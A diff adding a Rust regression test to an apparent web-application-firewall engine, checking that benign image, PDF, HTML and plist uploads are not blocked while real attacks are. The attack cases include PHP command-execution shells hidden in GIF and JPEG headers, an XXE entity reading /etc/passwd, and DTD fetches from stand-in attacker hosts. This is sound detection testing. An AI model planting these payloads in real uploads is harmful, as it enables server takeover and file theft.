@@ -1194,3 +1194,82 @@ fn blaze_benign_families() {
     );
     assert!(fps.is_empty(), "{fps:#?}");
 }
+
+/// Edge report 2026-12-16: `<?=` bytes inside JPEG / PDF / ZIP parts were taken for PHP
+/// (rce-014), and standard HTML 4 / plist doctypes for XXE (xxe-001). 616 false blocks in a
+/// week on file uploads. Real payloads in the same places must still match.
+#[test]
+fn upload_false_positives_from_the_edge() {
+    let e = engine(1);
+    // Binary data with `<?=` here and there, as random bytes produce it.
+    let mut jpeg = jpeg();
+    for i in 0..200u32 {
+        jpeg.extend_from_slice(&[0xff, (i % 251) as u8, 0x1d]);
+        jpeg.extend_from_slice(b"<?=");
+        jpeg.extend_from_slice(&[0x8a, 0x00, (i % 97) as u8, b';', 0xe3]);
+    }
+    let mut pdf = pdf();
+    pdf.extend_from_slice(b"stream\n\x9c<?= \xd1\x07\x00 (?> endstream");
+    for (name, ct, content) in [
+        ("photo.jpg", "image/jpeg", jpeg),
+        ("scan.pdf", "application/pdf", pdf),
+        (
+            "page.html",
+            "text/html",
+            br#"<!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 4.0 Transitional//EN" "http://www.w3.org/TR/REC-html40/loose.dtd"><html><body>Hi</body></html>"#.to_vec(),
+        ),
+        (
+            "Info.plist",
+            "application/xml",
+            br#"<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd"><plist version="1.0"><dict/></plist>"#.to_vec(),
+        ),
+        (
+            "old.html",
+            "text/html",
+            br#"<!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 4.0//EN"><html></html>"#.to_vec(),
+        ),
+    ] {
+        let f = inspect(&e, &upload("file", name, ct, &content));
+        assert!(f.is_empty(), "{name}: {:?}", ids(&f));
+    }
+    // Real attacks in the same uploads.
+    for (name, ct, content, rule) in [
+        (
+            "avatar.gif",
+            "image/gif",
+            b"GIF89a\x01\x00\x01\x00<?=`$_GET[0]`?>".to_vec(),
+            "rce-014",
+        ),
+        (
+            "x.jpg",
+            "image/jpeg",
+            b"\xff\xd8\xff\xe0<?= system($_REQUEST['c']); ?>".to_vec(),
+            "rce-014",
+        ),
+        (
+            "a.xml",
+            "application/xml",
+            br#"<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>"#.to_vec(),
+            "xxe-001",
+        ),
+        (
+            "b.xml",
+            "application/xml",
+            br#"<?xml version="1.0"?><!DOCTYPE r SYSTEM "http://203.0.113.5/evil.dtd"><r/>"#.to_vec(),
+            "xxe-001",
+        ),
+        (
+            "c.svg",
+            "image/svg+xml",
+            br#"<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://oob.attacker.example/x.dtd"><svg/>"#.to_vec(),
+            "xxe-001",
+        ),
+    ] {
+        let f = inspect(&e, &upload("file", name, ct, &content));
+        assert!(
+            f.iter().any(|x| x.rule_id == rule),
+            "{name}: {:?}",
+            ids(&f)
+        );
+    }
+}
